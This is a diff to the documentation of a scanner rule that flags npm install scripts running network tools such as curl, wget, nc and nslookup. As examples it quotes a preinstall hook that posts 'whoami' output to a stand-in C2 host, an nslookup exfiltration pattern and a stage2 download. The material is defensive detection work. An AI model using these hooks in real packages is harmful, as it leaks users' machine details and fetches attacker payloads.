@@ -80,14 +80,27 @@ also match.
 IP addresses and host names in the same file are reported as extra findings
 naming the host.
 
+Also: an install script (or an `npm run` script it calls, or a shell script
+it runs) that runs a command-line network tool: `curl`, `wget`, `nc`,
+`ncat`, `netcat`, `telnet`, `nslookup`, `dig`, `host`, `ping` or `ping6`,
+including inside `$(...)` or backticks. Words that are arguments (`echo curl`)
+and comment lines in shell scripts do not count. Added after the miss
+analysis (`eval/results/malware/misses.md`): many malicious packages send the
+machine's details out with `curl -d "$(whoami)" ...` or
+`nslookup $(hostname).<attacker domain>` and run no downloaded code, so LW002
+does not see them.
+
 **Why it matters:** the network is how a second stage is fetched and how
 stolen data leaves the machine.
 
 **Known false positives:** `esbuild` (falls back to downloading its binary
 from registry.npmjs.org). Not lowered for registry-only hosts: an attacker
-can publish a second stage to npm too.
+can publish a second stage to npm too. None of the 500 most downloaded
+packages runs a network tool in an install hook (checked 2026-12-09);
+legitimate installers that `curl` a prebuilt binary would match.
 
-**Example:** `lwfx-net-ip`: `https.get('https://203.0.113.20/stage2', ...)`.
+**Examples:** `lwfx-net-ip`: `https.get('https://203.0.113.20/stage2', ...)`;
+`"preinstall": "curl -s -X POST -d \"$(whoami)\" https://c2.example.invalid/x"`.
 
 ## LW005 Credential or secret access (`high`, `critical` with LW004)
 
